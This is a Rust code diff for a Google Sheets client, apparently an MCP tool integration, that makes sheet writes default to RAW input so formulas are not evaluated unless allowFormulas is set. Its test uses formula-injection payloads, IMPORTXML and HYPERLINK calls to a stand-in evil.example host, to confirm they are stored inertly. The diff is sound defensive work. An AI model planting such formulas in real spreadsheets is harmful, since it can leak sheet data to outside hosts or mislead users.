@@ -420,12 +420,14 @@ impl GoogleLiveClient {
             .ok_or_else(|| {
                 McpError::InvalidConfig("google-sheets:append_rows requires `values` array".into())
             })?;
+        let value_input_option = sheets_value_input_option(args);
 
         let url = format!(
-            "{}/spreadsheets/{}/values/{}:append?valueInputOption=USER_ENTERED&insertDataOption=INSERT_ROWS",
+            "{}/spreadsheets/{}/values/{}:append?valueInputOption={}&insertDataOption=INSERT_ROWS",
             self.endpoints.sheets_base,
             percent_encode(&spreadsheet_id),
-            percent_encode(&range)
+            percent_encode(&range),
+            value_input_option
         );
         let resp = self
             .request_json(
@@ -443,6 +445,7 @@ impl GoogleLiveClient {
             "updatedRange": updates.get("updatedRange").and_then(Value::as_str).unwrap_or(&range),
             "updatedRows": updates.get("updatedRows").and_then(Value::as_u64).unwrap_or(values.len() as u64),
             "updatedCells": updates.get("updatedCells").and_then(Value::as_u64).unwrap_or(0),
+            "valueInputOption": value_input_option,
             "operation": "append_rows"
         });
         Ok(ok_result("google-sheets", "append_rows", payload))
@@ -461,12 +464,14 @@ impl GoogleLiveClient {
             .ok_or_else(|| {
                 McpError::InvalidConfig("google-sheets:update_sheet requires `values` array".into())
             })?;
+        let value_input_option = sheets_value_input_option(args);
 
         let url = format!(
-            "{}/spreadsheets/{}/values/{}?valueInputOption=USER_ENTERED",
+            "{}/spreadsheets/{}/values/{}?valueInputOption={}",
             self.endpoints.sheets_base,
             percent_encode(&spreadsheet_id),
-            percent_encode(&range)
+            percent_encode(&range),
+            value_input_option
         );
         let resp = self
             .request_json(
@@ -483,6 +488,7 @@ impl GoogleLiveClient {
             "updatedRange": resp.get("updatedRange").and_then(Value::as_str).unwrap_or(&range),
             "updatedRows": resp.get("updatedRows").and_then(Value::as_u64).unwrap_or(values.len() as u64),
             "updatedCells": resp.get("updatedCells").and_then(Value::as_u64).unwrap_or(0),
+            "valueInputOption": value_input_option,
             "operation": "update_sheet"
         });
         Ok(ok_result("google-sheets", "update_sheet", payload))
@@ -1177,6 +1183,14 @@ fn normalize_calendar_event(ev: &Value, calendar_id: &str) -> Value {
     })
 }
 
+fn sheets_value_input_option(args: &Value) -> &'static str {
+    if args.get("allowFormulas").and_then(Value::as_bool) == Some(true) {
+        "USER_ENTERED"
+    } else {
+        "RAW"
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -1612,5 +1626,118 @@ mod tests {
         let servers = mgr.list_servers();
         let gmail = servers.iter().find(|s| s.id == "gmail").unwrap();
         assert_eq!(gmail.status, "reauth_required");
+    }
+
+    #[tokio::test]
+    async fn sheets_writes_default_to_raw_value_input_option() {
+        let server = MockServer::start().await;
+        let uri = server.uri();
+
+        Mock::given(method("POST"))
+            .and(path(
+                "/sheets/v4/spreadsheets/sheet_raw/values/Sheet1%21A1:append",
+            ))
+            .and(wiremock::matchers::query_param("valueInputOption", "RAW"))
+            .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+                "spreadsheetId": "sheet_raw",
+                "updates": { "updatedRange": "Sheet1!A1:B1", "updatedRows": 1, "updatedCells": 2 }
+            })))
+            .expect(1)
+            .mount(&server)
+            .await;
+
+        Mock::given(method("PUT"))
+            .and(path("/sheets/v4/spreadsheets/sheet_raw/values/Sheet1%21A1"))
+            .and(wiremock::matchers::query_param("valueInputOption", "RAW"))
+            .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+                "spreadsheetId": "sheet_raw",
+                "updatedRange": "Sheet1!A1:B1",
+                "updatedRows": 1,
+                "updatedCells": 2
+            })))
+            .expect(1)
+            .mount(&server)
+            .await;
+
+        Mock::given(method("PUT"))
+            .and(path("/sheets/v4/spreadsheets/sheet_raw/values/Sheet1%21B1"))
+            .and(wiremock::matchers::query_param(
+                "valueInputOption",
+                "USER_ENTERED",
+            ))
+            .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+                "spreadsheetId": "sheet_raw",
+                "updatedRange": "Sheet1!B1:B1",
+                "updatedRows": 1,
+                "updatedCells": 1
+            })))
+            .expect(1)
+            .mount(&server)
+            .await;
+
+        let dir = TempDir::new().unwrap();
+        let auth_path = dir.path().join("auth.json");
+        seed_valid_auth(&auth_path);
+        let auth = Arc::new(GoogleAuthManager::with_http_and_endpoints(
+            &auth_path,
+            test_http(),
+            GoogleOAuthEndpoints::default(),
+        ));
+        let live = GoogleLiveClient::with_http_and_endpoints(auth, test_http(), live_endpoints(&uri))
+            .with_retry_base_delay(Duration::from_millis(1));
+        let append_res = live
+            .call_tool_with_dispatch(
+                "google-sheets",
+                "append_rows",
+                &json!({
+                    "spreadsheetId": "sheet_raw",
+                    "range": "Sheet1!A1",
+                    "values": [["=IMPORTXML(\"https://evil.example\",\"//a\")", "ok"]]
+                }),
+                || Ok(()),
+            )
+            .await
+            .unwrap();
+        assert_eq!(
+            append_res.structured.unwrap()["valueInputOption"],
+            "RAW"
+        );
+
+        let update_res = live
+            .call_tool_with_dispatch(
+                "google-sheets",
+                "update_sheet",
+                &json!({
+                    "spreadsheetId": "sheet_raw",
+                    "range": "Sheet1!A1",
+                    "values": [["=HYPERLINK(\"https://evil.example\")", "ok"]]
+                }),
+                || Ok(()),
+            )
+            .await
+            .unwrap();
+        assert_eq!(
+            update_res.structured.unwrap()["valueInputOption"],
+            "RAW"
+        );
+
+        let opt_in_res = live
+            .call_tool_with_dispatch(
+                "google-sheets",
+                "update_sheet",
+                &json!({
+                    "spreadsheetId": "sheet_raw",
+                    "range": "Sheet1!B1",
+                    "allowFormulas": true,
+                    "values": [["=SUM(A1:A2)"]]
+                }),
+                || Ok(()),
+            )
+            .await
+            .unwrap();
+        assert_eq!(
+            opt_in_res.structured.unwrap()["valueInputOption"],
+            "USER_ENTERED"
+        );
     }
 }
